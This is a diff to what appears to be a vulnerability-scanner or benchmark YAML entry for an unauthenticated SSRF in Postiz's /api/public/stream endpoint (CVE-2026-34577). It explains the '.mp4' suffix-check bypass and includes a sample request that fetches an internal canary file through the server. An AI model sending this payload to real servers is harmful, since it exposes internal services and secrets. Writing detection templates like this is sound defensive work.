@@ -15,7 +15,6 @@ info:
   targets:
     - postiz
   cve: CVE-2026-34577
-  cwe: CWE-918
   cvss:
     score: 8.6
     severity: high
@@ -40,6 +39,7 @@ info:
 vulnerabilities:
   - id: public_stream_ssrf
     name: "Unauthenticated SSRF via url parameter of /api/public/stream"
+    cwe: CWE-918
     description: |
       The url parameter is passed to fetch() after only checking that it ends with
       "mp4". Appending ?x=.mp4 (or a #.mp4 fragment, which fetch() drops) satisfies
@@ -49,6 +49,8 @@ vulnerabilities:
     endpoint: /api/public/stream
     method: GET
     param: url
+    location: query
+    auth_required: false
     request: |
       GET /api/public/stream?url=http://internal-canary/secret.txt?x=.mp4 HTTP/1.1
       Host: {{Hostname}}
